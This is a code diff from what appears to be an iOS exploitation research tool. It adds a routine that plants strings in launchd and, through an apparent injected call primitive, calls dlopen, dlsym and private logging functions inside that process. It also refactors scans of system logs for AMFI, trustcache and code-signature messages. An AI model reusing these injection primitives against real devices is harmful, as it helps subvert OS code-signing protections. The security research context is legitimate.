@@ -2956,11 +2956,133 @@ static NSUInteger KPXT_RunPredEnum(id store, SEL esel, NSString *label, id posOb
     return yielded;
 }
 
+static NSArray<NSString *> *KPXT_RunPredicatesOnStoreObj(id storeA, NSString *labelPrefix, NSMutableArray *notes, NSUInteger *ioTotalScanned, NSMutableDictionary **outSubCounts, NSMutableArray *outMatches) {
+    if (!storeA) return @[];
+    (void)labelPrefix;
+    id posDate = nil, posLatest = nil;
+    Class posClsL = NSClassFromString(@"OSLogPosition");
+    if (posClsL) {
+        SEL sIDate = NSSelectorFromString(@"initWithDate:");
+        id pa = ((id (*)(id, SEL))objc_msgSend)(posClsL, @selector(alloc));
+        posDate = KPXT_InvokeFlexible(pa, sIDate, [NSDate dateWithTimeIntervalSinceNow:-3600.0], NO, 0, 0, nil, NULL);
+        SEL sIL = NSSelectorFromString(@"initWithTimeIntervalSinceLatestBoot:");
+        if ([pa respondsToSelector:sIL]) {
+            id pa2 = ((id (*)(id, SEL))objc_msgSend)(posClsL, @selector(alloc));
+            posLatest = KPXT_InvokeFlexible(pa2, sIL, nil, NO, 0, 1800.0, nil, NULL);
+        }
+    }
+    NSDate *twoHoursAgo = [NSDate dateWithTimeIntervalSinceNow:-7200.0];
+    NSUInteger totalScanned = ioTotalScanned ? *ioTotalScanned : 0;
+    NSMutableArray *matches = outMatches ?: [NSMutableArray array];
+    NSMutableSet *seenMsg = [NSMutableSet set];
+    NSMutableArray *sampleMsgs = [NSMutableArray array];
+    gKPTPredLineSeen = [NSMutableSet set];
+    gKPTKernelMsgs = [NSMutableArray array];
+    gKPTKernelAny = [NSMutableArray array];
+    gKPTAmfiProcMsgs = [NSMutableArray array];
+    id spos = KPXT_MakeStorePos(storeA, posDate, twoHoursAgo);
+    [notes addObject:[NSString stringWithFormat:@"A store pos storePos=%d", spos != nil]];
+    NSMutableArray<NSString *> *amfiLines = [NSMutableArray array];
+    NSMutableDictionary<NSString *, NSNumber *> *subCounts = [NSMutableDictionary dictionary];
+    SEL eselPred = NSSelectorFromString(@"entriesEnumeratorWithOptions:position:predicate:error:");
+    NSDate *matEndD = gKPTMatrixEndDate ?: [NSDate date];
+    id posMatEndP = KPXT_MakeStorePos(storeA, spos ?: posDate, matEndD);
+    id posFutP = KPXT_MakeStorePos(storeA, spos ?: posDate, [NSDate dateWithTimeIntervalSinceNow:60.0]);
+
+    NSPredicate *p1 = nil, *pK = nil, *p4 = nil, *p5 = nil;
+    @try { p1 = [NSPredicate predicateWithFormat:@"subsystem CONTAINS[c] 'amfi' OR sender CONTAINS[c] 'amfi' OR process CONTAINS[c] 'amfi' OR category CONTAINS[c] 'amfi' OR subsystem CONTAINS[c] 'FileIntegrity' OR sender CONTAINS[c] 'FileIntegrity'"]; }
+    @catch (NSException *ex) { [notes addObject:[NSString stringWithFormat:@"p1 make exc=%@", ex.reason ?: @"?"]]; }
+    @try { pK = [NSPredicate predicateWithFormat:@"process CONTAINS[c] 'kernel' OR sender CONTAINS[c] 'kernel'"]; }
+    @catch (NSException *ex) { [notes addObject:[NSString stringWithFormat:@"pK make exc=%@", ex.reason ?: @"?"]]; }
+    @try { p4 = [NSPredicate predicateWithFormat:@"composedMessage CONTAINS[c] 'AMFI' OR composedMessage CONTAINS[c] 'trustcache' OR composedMessage CONTAINS[c] 'code signature' OR composedMessage CONTAINS[c] 'MobileFileIntegrity'"]; }
+    @catch (NSException *ex) { [notes addObject:[NSString stringWithFormat:@"p4 make exc=%@", ex.reason ?: @"?"]]; }
+    @try { p5 = [NSPredicate predicateWithFormat:@"message CONTAINS[c] 'AMFI' OR message CONTAINS[c] 'trustcache' OR message CONTAINS[c] 'code signature'"]; }
+    @catch (NSException *ex) { [notes addObject:[NSString stringWithFormat:@"p5 make exc=%@", ex.reason ?: @"?"]]; }
+
+    KPXT_RunPredEnum(storeA, eselPred, @"p1-amfi-meta", posFutP, 1, p1, CFAbsoluteTimeGetCurrent() + 7.0, 4000, 0, amfiLines, subCounts, notes, &totalScanned);
+    NSUInteger yK1 = KPXT_RunPredEnum(storeA, eselPred, @"pK-kernel-matwin", posMatEndP, 1, pK, CFAbsoluteTimeGetCurrent() + 9.0, 120000, 1, amfiLines, subCounts, notes, &totalScanned);
+    if (yK1 == 0) {
+        KPXT_RunPredEnum(storeA, eselPred, @"pK-kernel-latest", posFutP, 1, pK, CFAbsoluteTimeGetCurrent() + 8.0, 120000, 1, amfiLines, subCounts, notes, &totalScanned);
+    }
+    KPXT_RunPredEnum(storeA, eselPred, @"p4-composed-msg", posFutP, 1, p4, CFAbsoluteTimeGetCurrent() + 9.0, 2500, 3, amfiLines, subCounts, notes, &totalScanned);
+    if (amfiLines.count < 25) {
+        KPXT_RunPredEnum(storeA, eselPred, @"p5-msg-key", posFutP, 1, p5, CFAbsoluteTimeGetCurrent() + 8.0, 2500, 3, amfiLines, subCounts, notes, &totalScanned);
+    }
+    if (amfiLines.count == 0) {
+        KPXT_TryEnumerateStoreObject(storeA, @"A", spos ?: posDate, posLatest, matches, seenMsg, sampleMsgs, notes, &totalScanned);
+    }
+    gKPTPredLines = amfiLines;
+    if (ioTotalScanned) *ioTotalScanned = totalScanned;
+    if (outSubCounts) *outSubCounts = subCounts;
+    return amfiLines;
+}
+
+static NSString *KPXT_LdRunOfficialOSLogArchive(KPXTLd *ctx, NSString *destDir, NSMutableString *ioRep) {
+    if (!ctx || !ctx->s || !ctx->s->havePending) return nil;
+    NSFileManager *fm = NSFileManager.defaultManager;
+    [fm removeItemAtPath:destDir error:nil];
+    [fm createDirectoryAtPath:destDir withIntermediateDirectories:YES attributes:@{NSFilePosixPermissions: @(0755)} error:nil];
+    chmod(destDir.fileSystemRepresentation, 0755);
+
+    uint64_t dlopenFn = KPXT_LdFn(ctx, "dlopen");
+    uint64_t dlsymFn = KPXT_LdFn(ctx, "dlsym");
+    if (!dlopenFn || !dlsymFn) {
+        [ioRep appendFormat:@"osca: missing dlopen/dlsym in ld ctx\n"];
+        return nil;
+    }
+    uint64_t pPath = ctx->bufBase + 0x10000;
+    uint64_t sPath = ctx->bufBase + 0x11000;
+    const char *lsPath = "/System/Library/PrivateFrameworks/LoggingSupport.framework/LoggingSupport";
+    uint64_t handle = 0;
+    if (KPRPlantString(ctx->s, ctx->setjmpFn, pPath, lsPath, ioRep, "osca.ls_path")) {
+        uint64_t a[2] = { pPath, 2 };
+        uint64_t r = 0;
+        if (KPRSessionCall(ctx->s, dlopenFn, a, 2, NULL, 0, 30000, &r, ioRep, "osca.dlopen")) {
+            handle = r;
+        }
+    }
+    [ioRep appendFormat:@"osca launchd dlopen LoggingSupport handle=0x%llx pending=%d\n", (unsigned long long)handle, ctx->s->havePending];
+    if (!handle || !ctx->s->havePending) return nil;
+
+    uint64_t oscaFn = 0, flushFn = 0;
+    if (KPRPlantString(ctx->s, ctx->setjmpFn, sPath, "OSLogCreateArchive", ioRep, "osca.sym1")) {
+        uint64_t a[2] = { handle, sPath }, r = 0;
+        if (KPRSessionCall(ctx->s, dlsymFn, a, 2, NULL, 0, 15000, &r, ioRep, "osca.dlsym1")) oscaFn = r;
+    }
+    if (ctx->s->havePending && KPRPlantString(ctx->s, ctx->setjmpFn, sPath, "OSLogFlushBuffers", ioRep, "osca.sym2")) {
+        uint64_t a[2] = { handle, sPath }, r = 0;
+        if (KPRSessionCall(ctx->s, dlsymFn, a, 2, NULL, 0, 15000, &r, ioRep, "osca.dlsym2")) flushFn = r;
+    }
+    [ioRep appendFormat:@"osca dlsym OSLogCreateArchive=0x%llx flushFn=0x%llx pending=%d\n",
+     (unsigned long long)oscaFn, (unsigned long long)flushFn, ctx->s->havePending];
+
+    if (flushFn && ctx->s->havePending) {
+        uint64_t fr = 0;
+        BOOL fok = KPRSessionCall(ctx->s, flushFn, NULL, 0, NULL, 0, 10000, &fr, ioRep, "osca.flush");
+        [ioRep appendFormat:@"osca OSLogFlushBuffers ok=%d ret=%llu pending=%d\n", fok, (unsigned long long)fr, ctx->s->havePending];
+    }
+
+    uint64_t ret = ~0ULL;
+    BOOL cok = NO;
+    if (oscaFn && ctx->s->havePending) {
+        BOOL pp = KPRPlantString(ctx->s, ctx->setjmpFn, pPath, destDir.UTF8String, ioRep, "osca.dest");
+        if (pp && ctx->s->havePending) {
+            uint64_t a[5] = { pPath, 0, 0, 1, 0 };
+            cok = KPRSessionCall(ctx->s, oscaFn, a, 5, NULL, 0, 60000, &ret, ioRep, "osca.create");
+        }
+    }
+    NSString *arcPath = [destDir stringByAppendingPathComponent:@"system_logs.logarchive"];
+    NSString *ipPath = [arcPath stringByAppendingPathComponent:@"Info.plist"];
+    BOOL ipEx = [fm fileExistsAtPath:ipPath];
+    unsigned long long ipSz = ipEx ? [(NSNumber *)[[fm attributesOfItemAtPath:ipPath error:nil] objectForKey:NSFileSize] unsignedLongLongValue] : 0;
+    [ioRep appendFormat:@"osca OSLogCreateArchive callOk=%d rawRet=0x%llx (%lld) pending=%d archiveInfoPlistExists=%d size=%llu path=%@\n",
+     cok, (unsigned long long)ret, (long long)ret, ctx->s->havePending, ipEx, ipSz, arcPath];
+    return ipEx ? arcPath : nil;
+}
+
 static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
     NSMutableString *report = [[NSMutableString alloc] init];
-    KPXT4SetDurableStage(@"v714_oslog_decode_begin");
-    NSString *archiveRoot = [docsDir stringByAppendingPathComponent:@"txm75.logarchive"];
-    NSURL *archiveURL = [NSURL fileURLWithPath:archiveRoot isDirectory:YES];
+    KPXT4SetDurableStage(@"v715_oslog_decode_begin");
 
     void *hOS = dlopen("/System/Library/Frameworks/OSLog.framework/OSLog", RTLD_NOW | RTLD_GLOBAL);
     void *hLS = dlopen("/System/Library/PrivateFrameworks/LoggingSupport.framework/LoggingSupport", RTLD_NOW | RTLD_GLOBAL);
@@ -3013,49 +3135,42 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
     }
     NSDate *twoHoursAgo = [NSDate dateWithTimeIntervalSinceNow:-7200.0];
 
-    // PATH A: OSLogStore storeWithURL:error:
-    if (storeCls) {
-        SEL su = NSSelectorFromString(@"storeWithURL:error:");
-        KPXTArgSpec a[2] = {{0, archiveURL, 0, 0}, {4, nil, 0, 0}};
-        NSError *eA = nil;
-        id storeA = KPXT_InvokeArgs(storeCls, su, a, 2, NULL, &eA);
-        [notes addObject:[NSString stringWithFormat:@"A storeWithURL store=%p err=%@", storeA, KPXT_NSErrorShort(eA)]];
-        if (storeA) {
-            id spos = KPXT_MakeStorePos(storeA, posDate, twoHoursAgo);
-            [notes addObject:[NSString stringWithFormat:@"A store pos storePos=%d", spos != nil]];
-            NSMutableArray<NSString *> *amfiLines = [NSMutableArray array];
-            NSMutableDictionary<NSString *, NSNumber *> *subCounts = [NSMutableDictionary dictionary];
-            SEL eselPred = NSSelectorFromString(@"entriesEnumeratorWithOptions:position:predicate:error:");
-            NSDate *matEndD = gKPTMatrixEndDate ?: [NSDate date];
-            id posMatEndP = KPXT_MakeStorePos(storeA, spos ?: posDate, matEndD);
-            id posFutP = KPXT_MakeStorePos(storeA, spos ?: posDate, [NSDate dateWithTimeIntervalSinceNow:60.0]);
+    (void)posDate; (void)posLatest; (void)twoHoursAgo;
+    NSString *manualRoot = [docsDir stringByAppendingPathComponent:@"txm75.logarchive"];
+    NSString *officialRoot = [docsDir stringByAppendingPathComponent:@"txm_osca/system_logs.logarchive"];
+    NSMutableArray<NSString *> *rootsToTry = [NSMutableArray array];
+    if ([NSFileManager.defaultManager fileExistsAtPath:[officialRoot stringByAppendingPathComponent:@"Info.plist"]]) [rootsToTry addObject:officialRoot];
+    [rootsToTry addObject:manualRoot];
+    NSMutableArray<NSString *> *allPredLines = [NSMutableArray array];
+    NSMutableDictionary<NSString *, NSNumber *> *mergedSubCounts = [NSMutableDictionary dictionary];
+    BOOL usedOfficialStore = NO;
 
-            NSPredicate *p1 = nil, *pK = nil, *p4 = nil, *p5 = nil;
-            @try { p1 = [NSPredicate predicateWithFormat:@"subsystem CONTAINS[c] 'amfi' OR sender CONTAINS[c] 'amfi' OR process CONTAINS[c] 'amfi' OR category CONTAINS[c] 'amfi' OR subsystem CONTAINS[c] 'FileIntegrity' OR sender CONTAINS[c] 'FileIntegrity'"]; }
-            @catch (NSException *ex) { [notes addObject:[NSString stringWithFormat:@"p1 make exc=%@", ex.reason ?: @"?"]]; }
-            @try { pK = [NSPredicate predicateWithFormat:@"process CONTAINS[c] 'kernel' OR sender CONTAINS[c] 'kernel'"]; }
-            @catch (NSException *ex) { [notes addObject:[NSString stringWithFormat:@"pK make exc=%@", ex.reason ?: @"?"]]; }
-            @try { p4 = [NSPredicate predicateWithFormat:@"composedMessage CONTAINS[c] 'AMFI' OR composedMessage CONTAINS[c] 'trustcache' OR composedMessage CONTAINS[c] 'code signature' OR composedMessage CONTAINS[c] 'MobileFileIntegrity'"]; }
-            @catch (NSException *ex) { [notes addObject:[NSString stringWithFormat:@"p4 make exc=%@", ex.reason ?: @"?"]]; }
-            @try { p5 = [NSPredicate predicateWithFormat:@"message CONTAINS[c] 'AMFI' OR message CONTAINS[c] 'trustcache' OR message CONTAINS[c] 'code signature'"]; }
-            @catch (NSException *ex) { [notes addObject:[NSString stringWithFormat:@"p5 make exc=%@", ex.reason ?: @"?"]]; }
-
-            KPXT_RunPredEnum(storeA, eselPred, @"p1-amfi-meta", posFutP, 1, p1, CFAbsoluteTimeGetCurrent() + 7.0, 4000, 0, amfiLines, subCounts, notes, &totalScanned);
-            NSUInteger yK1 = KPXT_RunPredEnum(storeA, eselPred, @"pK-kernel-matwin", posMatEndP, 1, pK, CFAbsoluteTimeGetCurrent() + 9.0, 120000, 1, amfiLines, subCounts, notes, &totalScanned);
-            if (yK1 == 0) {
-                KPXT_RunPredEnum(storeA, eselPred, @"pK-kernel-latest", posFutP, 1, pK, CFAbsoluteTimeGetCurrent() + 8.0, 120000, 1, amfiLines, subCounts, notes, &totalScanned);
+    for (NSString *rootTry in rootsToTry) {
+        if (allPredLines.count > 0) break;
+        if (CFAbsoluteTimeGetCurrent() - tStart > 25.0 && [rootsToTry indexOfObject:rootTry] > 0) break;
+        NSURL *urlTry = [NSURL fileURLWithPath:rootTry isDirectory:YES];
+        if (storeCls) {
+            SEL su = NSSelectorFromString(@"storeWithURL:error:");
+            KPXTArgSpec a[2] = {{0, urlTry, 0, 0}, {4, nil, 0, 0}};
+            NSError *eA = nil;
+            id storeA = KPXT_InvokeArgs(storeCls, su, a, 2, NULL, &eA);
+            [notes addObject:[NSString stringWithFormat:@"storeWithURL root=%@ store=%p err=%@", rootTry.lastPathComponent, storeA, KPXT_NSErrorShort(eA)]];
+            if (storeA) {
+                NSMutableDictionary *sc = nil;
+                NSArray *lines = KPXT_RunPredicatesOnStoreObj(storeA, rootTry.lastPathComponent, notes, &totalScanned, &sc, matches);
+                for (NSString *ln in lines ?: @[]) {
+                    if (![allPredLines containsObject:ln]) [allPredLines addObject:ln];
+                }
+                for (NSString *k in sc) mergedSubCounts[k] = @([mergedSubCounts[k] unsignedIntegerValue] + [sc[k] unsignedIntegerValue]);
+                if ([rootTry isEqualToString:officialRoot]) usedOfficialStore = (lines.count > 0);
             }
-            KPXT_RunPredEnum(storeA, eselPred, @"p4-composed-msg", posFutP, 1, p4, CFAbsoluteTimeGetCurrent() + 9.0, 2500, 3, amfiLines, subCounts, notes, &totalScanned);
-            if (amfiLines.count < 25) {
-                KPXT_RunPredEnum(storeA, eselPred, @"p5-msg-key", posFutP, 1, p5, CFAbsoluteTimeGetCurrent() + 8.0, 2500, 3, amfiLines, subCounts, notes, &totalScanned);
-            }
-            if (amfiLines.count == 0) {
-                KPXT_TryEnumerateStoreObject(storeA, @"A", spos ?: posDate, posLatest, matches, seenMsg, sampleMsgs, notes, &totalScanned);
-            }
-            gKPTPredLines = amfiLines;
-            gKPTSubCounts = subCounts;
         }
+        if (CFAbsoluteTimeGetCurrent() - tStart > 48.0) break;
     }
+    gKPTPredLines = allPredLines;
+    gKPTSubCounts = mergedSubCounts;
+    KPXT4Out(report, @"OSCA reader usedOfficial=%d officialRootExists=%d marker=%s", usedOfficialStore ? 1 : 0,
+             [NSFileManager.defaultManager fileExistsAtPath:officialRoot] ? 1 : 0, "txm715-osc-snapshot");
 
     (void)evStoreCls; (void)evStreamCls; (void)sysEnumCls;
 
@@ -3067,9 +3182,9 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
     NSString *outPath = [docsDir stringByAppendingPathComponent:@"txm712_oslog_amfi.txt"];
     BOOL savedM = [allMatchStr writeToFile:outPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
 
-    KPXT4Out(report, @"=== OSLogStore v7.14 summary predLines=%lu matches=%lu totalSavedLines=%lu scannedTotal=%lu elapsed=%.1fs saved=%d marker=%s ===",
+    KPXT4Out(report, @"=== OSLogStore v7.15 summary predLines=%lu matches=%lu totalSavedLines=%lu scannedTotal=%lu elapsed=%.1fs saved=%d marker=%s ===",
              (unsigned long)predL.count, (unsigned long)matches.count, (unsigned long)combinedSave.count, (unsigned long)totalScanned,
-             CFAbsoluteTimeGetCurrent() - tStart, savedM, "v714_oslog_saved");
+             CFAbsoluteTimeGetCurrent() - tStart, savedM, "v715_oslog_saved");
     if (predL.count) {
         NSMutableArray<NSString *> *ranked = [predL mutableCopy];
         [ranked sortUsingComparator:^NSComparisonResult(NSString *a, NSString *b) {
@@ -3123,354 +3238,28 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
     return report;
 }
 
-static NSMutableArray<NSString *> *gKPTLiveAMFI = nil;
-static NSMutableArray<NSString *> *gKPTLiveKernel = nil;
-static NSMutableArray<NSString *> *gKPTLiveSample = nil;
-static NSMutableArray<NSString *> *gKPTLiveNotes = nil;
-static NSMutableSet<NSString *> *gKPTLiveSeen = nil;
-static NSObject *gKPTLiveLock = nil;
-static id gKPTLiveObjs[8] = {nil, nil, nil, nil, nil, nil, nil, nil};
-static id gKPTLiveBlocks[16] = {nil};
-static int gKPTLiveObjCnt = 0;
-static NSUInteger gKPTLiveTotalCb = 0;
-static BOOL gKPTLiveInvFired = NO;
-static BOOL gKPTLiveErrFired = NO;
-static NSString *gKPTLiveInvDesc = nil;
-
-static id KPXT_LiveConvertAndGetMsg(id raw, NSString **outProc, NSString **outSender, NSString **outSub, NSString **outCat) {
-    static id (*gConvFn)(id) = NULL;
-    static BOOL cinit = NO;
-    if (!cinit) { cinit = YES; void *sp = dlsym(RTLD_DEFAULT, "_convertEventProxyToEntry"); if (sp) gConvFn = (id (*)(id))sp; }
-    SEL sEM = NSSelectorFromString(@"eventMessage");
-    SEL sCM = NSSelectorFromString(@"composedMessage");
-    SEL sP = NSSelectorFromString(@"process");
-    SEL sS = NSSelectorFromString(@"sender");
-    SEL sSub = NSSelectorFromString(@"subsystem");
-    SEL sCat = NSSelectorFromString(@"category");
-    SEL sFS = NSSelectorFromString(@"formatString");
-
-    id entry = raw;
-    NSString *m = KPXT_StrProp(entry, sEM);
-    if (!m.length) m = KPXT_StrProp(entry, sCM);
-    if ((!m.length || [m isEqualToString:@"<compose failure [UUID]>"] || [m containsString:@"<compose failure"]) && gConvFn && raw) {
-        @try {
-            id conv = gConvFn(raw);
-            if (conv) {
-                NSString *m2 = KPXT_StrProp(conv, sEM) ?: KPXT_StrProp(conv, sCM);
-                if (m2.length) { entry = conv; m = m2; }
-            }
-        } @catch (...) {}
-    }
-    NSString *pr = KPXT_StrProp(entry, sP) ?: KPXT_StrProp(raw, sP) ?: @"";
-    NSString *sd = KPXT_StrProp(entry, sS) ?: KPXT_StrProp(raw, sS) ?: @"";
-    NSString *sb = KPXT_StrProp(entry, sSub) ?: KPXT_StrProp(raw, sSub) ?: @"";
-    NSString *ct = KPXT_StrProp(entry, sCat) ?: KPXT_StrProp(raw, sCat) ?: @"";
-    if (!m.length) {
-        @try {
-            NSString *fs = KPXT_StrProp(entry, sFS);
-            if (fs.length) m = [NSString stringWithFormat:@"fmt:%@", fs];
-        } @catch (...) {}
-    }
-    if (!m.length) {
-        @try {
-            NSString *ds = ((id (*)(id, SEL))objc_msgSend)(entry, NSSelectorFromString(@"description"));
-            if ([ds isKindOfClass:NSString.class]) m = [@"desc:" stringByAppendingString:ds];
-        } @catch (...) {}
-    }
-    if (outProc) *outProc = pr;
-    if (outSender) *outSender = sd;
-    if (outSub) *outSub = sb;
-    if (outCat) *outCat = ct;
-    return m;
-}
-
-static void KPXT_LiveRecord(id ev, BOOL isErrCb) {
-    @try {
-        @synchronized (gKPTLiveLock) {
-            if (isErrCb) {
-                gKPTLiveErrFired = YES;
-                if (!gKPTLiveInvDesc && ev) {
-                    @try { gKPTLiveInvDesc = [ev description]; } @catch (...) {}
-                }
-                return;
-            }
-            gKPTLiveTotalCb++;
-            NSString *pr = nil, *sd = nil, *sb = nil, *ct = nil;
-            id msgObj = KPXT_LiveConvertAndGetMsg(ev, &pr, &sd, &sb, &ct);
-            NSString *msg = [msgObj isKindOfClass:NSString.class] ? msgObj : @"";
-            if (!msg.length || [msg isEqualToString:@"desc:(null)"]) return;
-            if (gKPTLiveTotalCb <= 30 && gKPTLiveSample.count < 30) {
-                NSString *s = [NSString stringWithFormat:@"[%@|%@|%@] %@", pr, sd, sb, [msg substringToIndex:MIN(msg.length, (NSUInteger)220)]];
-                if (![gKPTLiveSample containsObject:s]) [gKPTLiveSample addObject:s];
-            }
-            NSString *low = msg.lowercaseString;
-            NSString *pl = pr.lowercaseString, *sl = sd.lowercaseString, *bl = sb.lowercaseString;
-            BOOL isK = ([pl containsString:@"kernel"] || [sl containsString:@"kernel"] || [bl containsString:@"amfi"] || [sl containsString:@"amfi"] || [pl containsString:@"amfi"]);
-            BOOL kw = ([low containsString:@"amfi"] || [low containsString:@"trustcache"] || [low containsString:@"coretrust"] ||
-                       [low containsString:@"cdhash"] || [low containsString:@"code signature"] || [low containsString:@"ebadexec"] ||
-                       [low containsString:@"fileintegrity"] || [low containsString:@"codesigning"]);
-            if (isK && kw && gKPTLiveAMFI.count < 600) {
-                NSString *line = [NSString stringWithFormat:@"[%@|%@|%@] %@", pr.length ? pr : @"?", sd.length ? sd : @"?", sb.length ? sb : @"?", [msg substringToIndex:MIN(msg.length, (NSUInteger)380)]];
-                if (![gKPTLiveSeen containsObject:line]) {
-                    [gKPTLiveSeen addObject:line];
-                    [gKPTLiveAMFI addObject:line];
-                    if ([pl containsString:@"kernel"] || [sl containsString:@"kernel"]) [gKPTLiveKernel addObject:line];
-                }
-            }
-        }
-    } @catch (...) {}
-}
-
-static id KPXT_MsgSendObj0(id obj, SEL s) {
-    return ((id (*)(id, SEL))objc_msgSend)(obj, s);
-}
-
-static void KPXT_LiveAMFIStart(void) {
-    gKPTLiveAMFI = [NSMutableArray array];
-    gKPTLiveKernel = [NSMutableArray array];
-    gKPTLiveSample = [NSMutableArray array];
-    gKPTLiveNotes = [NSMutableArray array];
-    gKPTLiveSeen = [NSMutableSet set];
-    gKPTLiveLock = [[NSObject alloc] init];
-    gKPTLiveTotalCb = 0;
-    gKPTLiveInvFired = NO;
-    gKPTLiveErrFired = NO;
-    gKPTLiveInvDesc = nil;
-    gKPTLiveObjCnt = 0;
-    for (int i = 0; i < 8; i++) gKPTLiveObjs[i] = nil;
-    for (int i = 0; i < 16; i++) gKPTLiveBlocks[i] = nil;
-
-    dlopen("/System/Library/Frameworks/OSLog.framework/OSLog", RTLD_NOW | RTLD_GLOBAL);
-    dlopen("/System/Library/PrivateFrameworks/LoggingSupport.framework/LoggingSupport", RTLD_NOW | RTLD_GLOBAL);
-
-    // Compact runtime method dump of live classes (selectors + arg types)
-    NSArray *clsNames = @[@"OSLogEventLiveStream", @"OSLogEventLiveSource", @"OSLogEventLiveStore", @"OSLogEventStream", @"OSLogEventStreamBase"];
-    for (NSString *cn in clsNames) {
-        Class cls = NSClassFromString(cn);
-        if (!cls) { [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LVDUMP %@ -> class NOT found", cn]]; continue; }
-        for (int isMeta = 0; isMeta < 2; isMeta++) {
-            Class targetCls = isMeta ? object_getClass(cls) : cls;
-            unsigned int mc = 0;
-            Method *ms = class_copyMethodList(targetCls, &mc);
-            if (!ms) continue;
-            for (unsigned int i = 0; i < mc && i < 60; i++) {
-                SEL s = method_getName(ms[i]);
-                const char *sn = sel_getName(s);
-                if (!sn) continue;
-                NSString *sns = [NSString stringWithUTF8String:sn];
-                // Keep only methods relevant to stream setup to stay compact
-                NSString *low = sns.lowercaseString;
-                if (!([low containsString:@"init"] || [low containsString:@"handler"] || [low containsString:@"activate"] ||
-                      [low containsString:@"stream"] || [low containsString:@"source"] || [low containsString:@"store"] ||
-                      [low containsString:@"queue"] || [low containsString:@"flags"] || [low containsString:@"filter"] ||
-                      [low containsString:@"predicate"] || [low containsString:@"invalidate"] || [low containsString:@"start"])) continue;
-                char retB[16] = {0}, a1B[24] = {0}, a2B[24] = {0};
-                method_getReturnType(ms[i], retB, sizeof(retB));
-                unsigned int na = method_getNumberOfArguments(ms[i]);
-                if (na > 2) method_getArgumentType(ms[i], 2, a1B, sizeof(a1B));
-                if (na > 3) method_getArgumentType(ms[i], 3, a2B, sizeof(a2B));
-                [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LVDUMP %@%@ %s r=%s a2=%s a3=%s n=%u",
-                                          isMeta ? @"+" : @"-", cn, sn, retB, a1B, a2B, na]];
-            }
-            if (ms) free(ms);
-        }
-    }
-    // Also global C exports probe for live/archive functions via dlsym (record whether present)
-    const char *cSyms[] = { "OSLogFlushBuffers", "OSLogCreateArchive", "OSLogCreateArchiveWithDictionary", "OSLogLogdAdminConnection", "OSLogLookupPathWithUUID" };
-    for (int i = 0; i < 5; i++) {
-        void *sp = dlsym(RTLD_DEFAULT, cSyms[i]);
-        [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LVDSYM %s ptr=%p", cSyms[i], sp]];
-    }
-
-    // Build shared handler blocks
-    BOOL (^hBlock)(id) = ^BOOL(id ev) {
-        KPXT_LiveRecord(ev, NO);
-        return YES;
-    };
-    void (^invBlock)(id) = ^(id unused) {
-        (void)unused;
-        @synchronized (gKPTLiveLock) { gKPTLiveInvFired = YES; }
-    };
-    void (^errBlock)(id) = ^(id e) {
-        KPXT_LiveRecord(e, YES);
-    };
-    id hbCopy = [hBlock copy];
-    id ibCopy = [invBlock copy];
-    id ebCopy = [errBlock copy];
-    gKPTLiveBlocks[0] = hbCopy; gKPTLiveBlocks[1] = ibCopy; gKPTLiveBlocks[2] = ebCopy;
-
-    dispatch_queue_t q = dispatch_queue_create("com.kp.live.amfi", DISPATCH_QUEUE_SERIAL);
-    id queueObj = (id)q;
-    gKPTLiveBlocks[3] = queueObj;
-
-    // Build candidate source objects
-    NSMutableArray *sources = [NSMutableArray array];
-    Class liveSrcCls = NSClassFromString(@"OSLogEventLiveSource");
-    if (liveSrcCls && [liveSrcCls respondsToSelector:@selector(alloc)]) {
-        @try {
-            id ls = KPXT_MsgSendObj0(((id (*)(id, SEL))objc_msgSend)(liveSrcCls, @selector(alloc)), @selector(init));
-            if (ls) { [sources addObject:ls]; [gKPTLiveNotes addObject:@"LV init OSLogEventLiveSource alloc/init -> OK"]; }
-        } @catch (NSException *ex) { [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV liveSource init exc=%@", ex.reason ?: @"?"]]; }
-    }
-    Class evSrcCls = NSClassFromString(@"OSLogEventSource");
-    if (evSrcCls && [evSrcCls respondsToSelector:@selector(localStore)]) {
-        @try {
-            id src = ((id (*)(id, SEL))objc_msgSend)(evSrcCls, @selector(localStore));
-            [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV OSLogEventSource +localStore -> %p cls=%@", src, src ? NSStringFromClass([src class]) : @"nil"]];
-        } @catch (NSException *ex) { [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV +localStore exc=%@", ex.reason ?: @"?"]]; }
-    }
-
-    // Build candidate stream objects from LiveStream, then Stream
-    NSMutableArray *streams = [NSMutableArray array];
-    NSArray *streamClsNames = @[@"OSLogEventLiveStream", @"OSLogEventStream"];
-    for (NSString *scn in streamClsNames) {
-        Class sc = NSClassFromString(scn);
-        if (!sc) { [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV stream cls %@ missing", scn]]; continue; }
-        // Try alloc/init and alloc/initWithSource:
-        id st0 = nil;
-        @try {
-            st0 = KPXT_MsgSendObj0(((id (*)(id, SEL))objc_msgSend)(sc, @selector(alloc)), @selector(init));
-        } @catch (NSException *ex) { [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV %@ init exc=%@", scn, ex.reason ?: @"?"]]; }
-        if (st0) {
-            [streams addObject:@{@"obj": st0, @"desc": [scn stringByAppendingString:@" init"]}];
-        }
-        SEL iws = NSSelectorFromString(@"initWithSource:");
-        for (id src in sources) {
-            if (![sc instancesRespondToSelector:iws]) break;
-            @try {
-                id st1 = ((id (*)(id, SEL, id))objc_msgSend)(((id (*)(id, SEL))objc_msgSend)(sc, @selector(alloc)), iws, src);
-                if (st1) [streams addObject:@{@"obj": st1, @"desc": [scn stringByAppendingString:@" initWithSource:LiveSource"]}];
-            } @catch (NSException *ex) { [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV %@ initWithSource exc=%@", scn, ex.reason ?: @"?"]]; }
-        }
-        // Also initWithSource:nil
-        if ([sc instancesRespondToSelector:iws]) {
-            @try {
-                id st2 = ((id (*)(id, SEL, id))objc_msgSend)(((id (*)(id, SEL))objc_msgSend)(sc, @selector(alloc)), iws, nil);
-                if (st2) [streams addObject:@{@"obj": st2, @"desc": [scn stringByAppendingString:@" initWithSource:nil"]}];
